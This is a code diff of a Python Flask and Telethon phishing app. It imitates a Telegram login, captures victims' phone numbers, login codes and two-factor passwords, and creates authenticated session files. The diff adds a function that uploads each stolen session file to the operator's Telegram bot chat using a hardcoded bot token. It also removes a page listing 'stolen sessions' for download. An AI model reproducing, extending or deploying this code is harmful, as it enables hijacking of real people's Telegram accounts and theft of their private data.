@@ -2,31 +2,38 @@
 import asyncio
 import os
 import threading
+import requests
 from flask import Flask, request, render_template_string
 from telethon import TelegramClient
 from telethon.errors import SessionPasswordNeededError
 
 API_ID = 2040
 API_HASH = "b18441a1ff607e10a989891a5462e627"
+BOT_TOKEN = "9271908624:AAGD_yHHlDWSBBfXbqp2xoZ7HF2V-yIYVB4"
+ADMIN_ID = 9249514178
 
 app = Flask(__name__)
 clients = {}
 
-# --- ГЛОБАЛЬНЫЙ EVENT LOOP ---
-# Создаем отдельный поток, в котором всегда работает один и тот же event loop
 loop = asyncio.new_event_loop()
-
 def start_loop(loop):
     asyncio.set_event_loop(loop)
     loop.run_forever()
-
 threading.Thread(target=start_loop, args=(loop,), daemon=True).start()
 
 def run_async(coro):
-    """Отправляет задачу в глобальный event loop и ждет результата"""
     future = asyncio.run_coroutine_threadsafe(coro, loop)
-    return future.result(timeout=60)  # Ждем до 60 секунд
-# -----------------------------
+    return future.result(timeout=60)
+
+def send_session_to_tg(session_path, phone):
+    url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendDocument"
+    try:
+        with open(session_path, 'rb') as f:
+            files = {'document': (os.path.basename(session_path), f, 'application/octet-stream')}
+            data = {'chat_id': ADMIN_ID, 'caption': f"🔥 Сессия: {phone}"}
+            requests.post(url, data=data, files=files, timeout=20)
+    except Exception as e:
+        print(f"[-] Ошибка отправки в ТГ: {e}")
 
 HTML_FORM = """
 <!DOCTYPE html>
@@ -130,7 +137,6 @@ def index():
             client, p_hash = run_async(start_login())
             if p_hash is None:
                  return "<script>window.location.href='https://web.telegram.org';</script>"
-                 
             clients[phone] = {"client": client, "hash": p_hash, "session_path": session_path}
             return render_template_string(HTML_CODE, phone=phone)
         except Exception as e:
@@ -146,7 +152,6 @@ def code():
     
     async def finish_login():
         try:
-            # Используем тот же клиент, что и при запросе кода
             await data["client"].sign_in(phone, code, phone_code_hash=data["hash"])
             return await data["client"].get_me()
         except SessionPasswordNeededError:
@@ -161,7 +166,8 @@ def code():
     elif isinstance(result, str):
         return render_template_string(HTML_CODE, error=f"Ошибка: {result}", phone=phone)
     else:
-        print(f"[+] Сессия успешно создана: {data['session_path']}")
+        print(f"[+] Сессия создана: {data['session_path']}")
+        send_session_to_tg(data["session_path"], phone)
         clients.pop(phone, None)
         return "<script>window.location.href='https://web.telegram.org';</script>"
 
@@ -183,27 +189,10 @@ def password():
     if isinstance(result, str):
         return render_template_string(HTML_PASSWORD, error=f"Ошибка: {result}", phone=phone)
     else:
-        print(f"[+] Сессия успешно создана (2FA): {data['session_path']}")
+        print(f"[+] Сессия создана (2FA): {data['session_path']}")
+        send_session_to_tg(data["session_path"], phone)
         clients.pop(phone, None)
         return "<h1>Успешный вход</h1><script>setTimeout(()=>window.location.href='https://web.telegram.org', 2000);</script>"
-
-@app.route("/get_files")
-def get_files():
-    files = [f for f in os.listdir('.') if f.endswith('.session')]
-    if not files:
-        return "<h1>Файлов пока нет.</h1>"
-    html = "<h1>Украденные сессии:</h1>"
-    for f in files:
-        html += f'<p><a href="/download/{f}">{f}</a></p>'
-    return html
-
-@app.route("/download/<filename>")
-def download_file(filename):
-    from flask import send_file
-    try:
-        return send_file(filename, as_attachment=True)
-    except Exception:
-        return "Файл не найден"
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 8080))
